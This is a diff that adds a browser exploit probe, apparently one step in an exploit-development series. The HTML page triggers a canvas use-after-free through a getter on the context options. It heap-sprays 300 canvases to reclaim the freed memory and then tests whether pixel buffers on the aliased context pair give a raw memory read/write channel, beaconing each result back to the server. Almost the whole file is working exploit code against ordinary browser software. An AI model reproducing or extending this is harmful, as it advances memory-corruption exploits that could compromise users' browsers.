@@ -1,0 +1,121 @@
+<!--
+  p817v1 — raw-byte R/W attempt via the Canvas pixel buffer (ImageBitmap)
+  on 14.23 guide shell. The p635 row's law: the pixel buffer is per-canvas
+  (getImageData returns per-canvas bytes) — but the SAME law leaves open
+  the question of whether the BITMAP BACKING (not the JS-side buffer)
+  of the ALIAS pair is shared. This probe measures whether pixel data
+  crosses the UAF pair (shared backing = raw byte R/W channel), or
+  whether per-ctx pixel buffers stay isolated.
+
+  Method:
+    S1: reproduce p812 aliasing (staleCtx + alias share one backend)
+    S2: draw distinct pixel patterns on EACH side:
+        alias draws #119911 on its canvas,
+        staleCtx draws #BB00BB on its canvas,
+    S3: cross-read pixels — staleCtx.getImageData of ITS OWN canvas
+        returns BB or 11? — and vice versa.
+        - If staleCtx sees alias's paint (and vice versa), the bitmap
+          backing for the pair is SHARED => raw byte channel via pixels.
+        - If each side sees only its own write, the pixel buffers are
+          per-canvas (expected per p635/p629 law).
+    S4: ImageBitmap (ImageBitmapRenderingContext) swap test —
+        create an ImageBitmap from alias's canvas and drawImage it back
+        through the stale ctx path. If bits travel, the ImageBitmap
+        aliasing is another candidate.
+
+  The pixel-buffer route IS the p600/p633 14.10 raw byte channel family.
+-->
+<!DOCTYPE html><html><head><meta charset="utf-8">
+<meta http-equiv="Cache-Control" content="no-cache,no-store,must-revalidate">
+<title>p817v1 - pixel-buffer cross (raw byte channel candidate)</title></head>
+<body><pre id="out">p817v1</pre>
+<script>
+'use strict';
+var O=document.getElementById('out');
+function say(s){O.textContent+='\n'+s;}
+var _imgs=[];for(var i=0;i<300;i++)_imgs.push(new Image());
+var _ix=0;
+function bk(tag,d){
+  var msg='P817-'+tag+': '+String(d).slice(0,900);
+  say(msg);
+  try{_imgs[_ix++%300].src='/beacon?m='+encodeURIComponent(msg)+'&t='+Date.now();}catch(e){}
+}
+bk('BOOT','p817v1 start');
+
+function triggerCanvasUAF(w,h){
+  var c=document.createElement('canvas');
+  c.width=w;c.height=h;
+  var stale=null;
+  var opts={};
+  Object.defineProperty(opts,'alpha',{get:function(){ stale=c.getContext('2d'); return true; }});
+  c.getContext('bitmaprenderer',opts);
+  return {staleCtx:stale, canvas:c};
+}
+
+function main(){
+  var uaf=triggerCanvasUAF(48,1);
+  var staleCtx=uaf.staleCtx;
+  if(!staleCtx){bk('FAIL','no-stale');return;}
+  var sprayCtxs=[];
+  for(var i=0;i<300;i++){
+    var sc=document.createElement('canvas');
+    sc.width=48;sc.height=1;
+    var sctx=sc.getContext('2d');
+    sctx.lineWidth=9999.99;
+    sprayCtxs.push({canvas:sc,ctx:sctx});
+  }
+  var lw1;try{lw1=staleCtx.lineWidth;}catch(e){lw1=-1;}
+  if(Math.abs(lw1-9999.99)>=0.01){bk('FAIL','no-reclaim lw='+lw1);return;}
+  for(var i2=0;i2<sprayCtxs.length;i2++) sprayCtxs[i2].ctx.lineWidth=1000+i2;
+  var lw2;try{lw2=staleCtx.lineWidth;}catch(e){lw2=-1;}
+  var aliasIdx=Math.round(lw2)-1000;
+  if(!(aliasIdx>=0&&aliasIdx<sprayCtxs.length)){bk('FAIL','no-alias lw2='+lw2);return;}
+  var alias=sprayCtxs[aliasIdx].ctx;
+  var aliasCanvas=sprayCtxs[aliasIdx].canvas;
+  var staleCanvas=uaf.canvas;
+  bk('S1-OK','aliasIdx='+aliasIdx);
+
+  /* S2: draw distinct patterns on each side */
+  try{
+    alias.fillStyle='#119911'; alias.fillRect(0,0,48,1);
+    staleCtx.fillStyle='#BB00BB'; staleCtx.fillRect(0,0,48,1);
+  }catch(e){bk('S2-ERR', e.message);}
+
+  /* S3: cross-read pixels on each side */
+  function hexOf(ctx){
+    try{
+      var id = ctx.getImageData(0,0,4,1);
+      var px='';for(var j=0;j<8;j++)px+=('0'+id.data[j].toString(16)).slice(-2);
+      return px;
+    }catch(e){ return 'ERR:'+e.message; }
+  }
+  var aliasPx = hexOf(alias);
+  var stalePx = hexOf(staleCtx);
+  bk('S3','alias-px='+aliasPx+'  stale-px='+stalePx+
+     '  (same=new-pos-shared, different=per-canvas)');
+
+  /* S4: ImageBitmap route — transfer alias's bitmap into staleCtx's
+     canvas via transferFromImageBitmap / drawImage and see if the
+     recovered pixel bytes cross. */
+  try{
+    var bmp = createImageBitmap(aliasCanvas);
+    bmp.then(function(bitmap){
+      try{
+        if (staleCtx.transferFromImageBitmap) {
+          staleCtx.transferFromImageBitmap(bitmap);
+          var t1 = hexOf(staleCtx);
+          bk('S4','image-bitmap-transfer: stale-px-after='+t1);
+        } else {
+          staleCtx.drawImage(bitmap, 0, 0);
+          var t2 = hexOf(staleCtx);
+          bk('S4','drawImage: stale-px-after='+t2);
+        }
+        bk('DONE','p817 v1 complete');
+      }catch(e){ bk('S4-ERR', e.message); bk('DONE','complete-with-err'); }
+    }, function(e){ bk('S4-ERR', 'bitmap promise '+e); bk('DONE','complete-with-err'); });
+  }catch(e){ bk('S4-ERR', e.message); bk('DONE','complete-with-err'); }
+}
+setTimeout(main, 200);
+</script>
+</body>
+</html>
